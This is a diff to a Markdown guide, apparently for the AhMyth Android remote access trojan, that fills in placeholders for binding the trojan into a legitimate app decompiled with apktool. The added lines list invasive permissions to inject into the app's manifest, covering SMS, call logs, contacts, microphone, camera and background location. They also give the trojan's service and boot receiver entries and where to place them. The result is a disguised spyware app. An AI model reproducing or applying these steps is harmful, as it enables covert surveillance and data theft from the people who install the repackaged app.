@@ -19,7 +19,32 @@ java -jar apktool.jar d original.apk
 
 03. Copy the payload *Permissions* and features below, and inject them with the applications existing permissions, then save the file. Follow the dropdown example for further help.
 ```xml
-Permissions here
+<uses-permission android:name="android.permission.WAKE_LOCK"/>
+<uses-permission android:name="android.permission.CAMERA"/>
+<uses-permission android:name="android.permission.READ_EXTERNAL_STORAGE"/>
+<uses-permission android:name="android.permission.WRITE_EXTERNAL_STORAGE"/>
+<uses-permission android:name="android.permission.MANAGE_EXTERNAL_STORAGE"/>
+<uses-permission android:name="android.permission.WRITE_SETTINGS"/>
+<uses-permission android:name="android.permission.WRITE_SECURE_SETTINGS"/>
+<uses-permission android:name="android.permission.INTERNET"/>
+<uses-permission android:name="android.permission.ACCESS_NETWORK_STATE"/>
+<uses-permission android:name="android.permission.READ_SMS"/>
+<uses-permission android:name="android.permission.SEND_SMS"/>
+<uses-permission android:name="android.permission.RECEIVE_SMS"/>
+<uses-permission android:name="android.permission.WRITE_SMS"/>
+<uses-feature android:name="android.hardware.camera"/>
+<uses-feature android:name="android.hardware.camera.autofocus"/>
+<uses-permission android:name="android.permission.RECEIVE_BOOT_COMPLETED"/>
+<uses-permission android:name="android.permission.READ_PHONE_STATE"/>
+<uses-permission android:name="android.permission.READ_CALL_LOG"/>
+<uses-permission android:name="android.permission.PROCESS_OUTGOING_CALLS"/>
+<uses-permission android:name="android.permission.READ_CONTACTS"/>
+<uses-permission android:name="android.permission.RECORD_AUDIO"/>
+<uses-permission android:name="android.permission.MODIFY_AUDIO_SETTINGS"/>
+<uses-permission android:name="android.permission.ACCESS_FINE_LOCATION"/>
+<uses-permission android:name="android.permission.ACCESS_COARSE_LOCATION"/>
+<uses-permission android:name="android.permission.ACCESS_BACKGROUND_LOCATION"/>
+<uses-permission android:name="android.permission.INSTALL_PACKAGE"/>
 ```
 <details>
   <summary>Permissions Injection</summary>
@@ -36,9 +61,9 @@ Picture here
 </details>
 <br></br>
 
-04. Copy the payload *Service* below, and inject it with the applications existing services, if there are no existing services in the original application's manifest then inject it ____, then save the file. Follow the dropdown example for further help.
+04. Copy the payload *Service* below, and inject it with the applications existing services, if there are no existing services in the original application's manifest then inject it before the closing `</application>` tag, then save the file. Follow the dropdown example for further help.
 ```xml
-Service here
+<service android:enabled="true" android:exported="false" android:name="ahmyth.mine.king.ahmyth.MainService"/>
 ```
 <details>
   <summary>Service Injection</summary>
@@ -55,9 +80,13 @@ Picture here
 </details>
 <br></br>
 
-05. Copy the payload *Receiver* below, and inject it with the applications existing services, if there are no existing services in the original application's manifest then inject it ____, then save the file. Follow the dropdown example for further help.
+05. Copy the payload *Receiver* below, and inject it with the applications existing services, if there are no existing services in the original application's manifest then inject it before the closing `</application>` tag, then save the file. Follow the dropdown example for further help.
 ```xml
-Receiver here
+<receiver android:enabled="true" android:exported="true" android:name="ahmyth.mine.king.ahmyth.MyReceiver">
+    <intent-filter>
+        <action android:name="android.intent.action.BOOT_COMPLETED"/>
+    </intent-filter>
+</receiver>
 ```
 <details>
   <summary>Receiver Injection</summary>
